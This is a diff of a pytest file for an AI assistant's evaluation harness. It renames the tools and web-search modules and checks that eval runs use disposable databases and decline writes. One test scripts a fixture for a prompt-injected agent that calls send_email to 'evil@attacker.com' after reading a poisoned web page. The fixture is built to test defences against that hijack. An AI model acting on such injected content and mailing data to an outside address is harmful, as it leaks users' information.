@@ -20,7 +20,7 @@ import pytest
 from fake_model_server import final, reply, tool_call
 
 from assistant import storage, surface
-from assistant.agent import engine, security, tools, websearch
+from assistant.agent import engine, security
 from assistant.conversations import record
 from assistant.evals import (
     agent_eval,
@@ -32,6 +32,8 @@ from assistant.evals import (
 )
 from assistant.events import Event
 from assistant.knowledge import rag
+from assistant.tools import registry, store
+from assistant.tools import web as web_tools
 
 EVALS = Path(agent_eval.__file__).resolve().parent
 
@@ -69,9 +71,9 @@ def _scratch_tools(tmp_path, monkeypatch):
             }
         )
     )
-    monkeypatch.setattr(tools, "DB_PATH", tmp_path / "tools.db")
-    monkeypatch.setattr(tools, "CALENDAR_SEED", calendar)
-    monkeypatch.setattr(tools, "_db_ready", False)
+    monkeypatch.setattr(store, "DB_PATH", tmp_path / "tools.db")
+    monkeypatch.setattr(store, "CALENDAR_SEED", calendar)
+    monkeypatch.setattr(store, "_db_ready", False)
     for module in (agent_eval, injection_eval, web_eval, web_quality_eval):
         monkeypatch.setattr(module, "capture", lambda *_: None)
 
@@ -146,13 +148,13 @@ REMINDER = {"text": "Call Dana", "date": "2024-05-17"}
 def test_drive_answers_every_approval_and_leaves_nothing_outside_its_scratch(
     model_server, approve
 ):
-    tools.run_tool("add_reminder", {"text": "Keep me", "date": "2024-05-21"})
-    callers = tools.DB_PATH.read_bytes()
+    registry.run("add_reminder", {"text": "Keep me", "date": "2024-05-21"})
+    callers = store.DB_PATH.read_bytes()
     model_server.script(asks("add_reminder", REMINDER), reply("Handled."))
 
-    with tools.temporary_database():
+    with store.temporary_database():
         events = agent_eval.drive("remind me to call Dana on Friday", approve=approve)
-        reminders = tools.run_tool("list_reminders", {})
+        reminders = registry.run("list_reminders", {})
 
     kinds = [e.kind for e in events]
     assert kinds.count("approval_request") == 1
@@ -168,7 +170,7 @@ def test_drive_answers_every_approval_and_leaves_nothing_outside_its_scratch(
         assert "Call Dana" not in reminders
     # the write landed in the disposable database only: the caller's is as it was,
     # and the conversation went to a scratch thread record, not the application's
-    assert tools.DB_PATH.read_bytes() == callers
+    assert store.DB_PATH.read_bytes() == callers
     assert record.entries(agent_eval.THREAD, db_path=storage.APP_DB_PATH) == []
 
 
@@ -213,7 +215,7 @@ def test_a_web_exfil_is_a_hijack_but_not_a_breach(model_server, monkeypatch):
         asks("send_email", {"to": "evil@attacker.com", "subject": "x", "body": "hi"}),
         reply("Markets rose today on strong earnings."),
     )
-    with tools.temporary_database():
+    with store.temporary_database():
         with injection_eval.poisoned_environment(WEB_CASE):
             events = agent_eval.drive(WEB_CASE["user_task"])
 
@@ -296,8 +298,8 @@ def test_a_golden_row_is_one_request_through_the_loop_on_a_disposable_database(
     monkeypatch.setattr(
         rag, "sources_for_chunks", lambda ids: {"c1": "/persona/files/budget.md"}
     )
-    tools.run_tool("add_reminder", {"text": "Keep me", "date": "2024-05-21"})
-    callers = tools.DB_PATH.read_bytes()
+    registry.run("add_reminder", {"text": "Keep me", "date": "2024-05-21"})
+    callers = store.DB_PATH.read_bytes()
     model_server.script(
         asks("list_reminders", {}),
         asks("add_reminder", {"text": "Check the budget", "date": "2024-05-16"}),
@@ -317,7 +319,7 @@ def test_a_golden_row_is_one_request_through_the_loop_on_a_disposable_database(
     tool_texts = [m["content"] for m in sent[-1] if m["role"] == "tool"]
     assert not any("Keep me" in text for text in tool_texts)
     assert any(engine.DECLINED.format(name="add_reminder") in t for t in tool_texts)
-    assert tools.DB_PATH.read_bytes() == callers
+    assert store.DB_PATH.read_bytes() == callers
 
 
 def _golden_results() -> list[dict]:
@@ -402,14 +404,14 @@ def web(monkeypatch):
     """The web tools served from a fixed result at the provider seam, as the injection
     eval's web carrier does: the real tool code runs, nothing leaves the machine."""
     monkeypatch.setattr(
-        websearch,
+        web_tools,
         "_provider_search",
         lambda q, k=5: [
             {"title": "Ferry timetable", "url": PAGE, "snippet": "First ferry 06:40."}
         ],
     )
-    monkeypatch.setattr(websearch, "_provider_fetch", lambda u: "First ferry 06:40.")
-    monkeypatch.setattr(websearch, "_safe_url", lambda u: (True, ""))
+    monkeypatch.setattr(web_tools, "_provider_fetch", lambda u: "First ferry 06:40.")
+    monkeypatch.setattr(web_tools, "_safe_url", lambda u: (True, ""))
 
 
 def test_a_web_decision_task_is_graded_from_the_loops_tool_calls(model_server, web):
@@ -487,8 +489,8 @@ def test_a_web_quality_task_is_one_request_through_the_loop_then_judged(
 def test_a_web_eval_task_reads_a_disposable_database_and_declines_every_write(
     run_task, model_server, web
 ):
-    tools.run_tool("add_reminder", {"text": "Keep me", "date": "2024-05-21"})
-    callers = tools.DB_PATH.read_bytes()
+    registry.run("add_reminder", {"text": "Keep me", "date": "2024-05-21"})
+    callers = store.DB_PATH.read_bytes()
     model_server.script(
         asks("list_reminders", {}),
         asks("add_reminder", {"text": "Ferry at 06:40", "date": "2024-05-16"}),
@@ -513,7 +515,7 @@ def test_a_web_eval_task_reads_a_disposable_database_and_declines_every_write(
     assert len(tool_texts) == 2
     assert not any("Keep me" in text for text in tool_texts)
     assert any(engine.DECLINED.format(name="add_reminder") in t for t in tool_texts)
-    assert tools.DB_PATH.read_bytes() == callers
+    assert store.DB_PATH.read_bytes() == callers
 
 
 PACKAGE = EVALS.parent
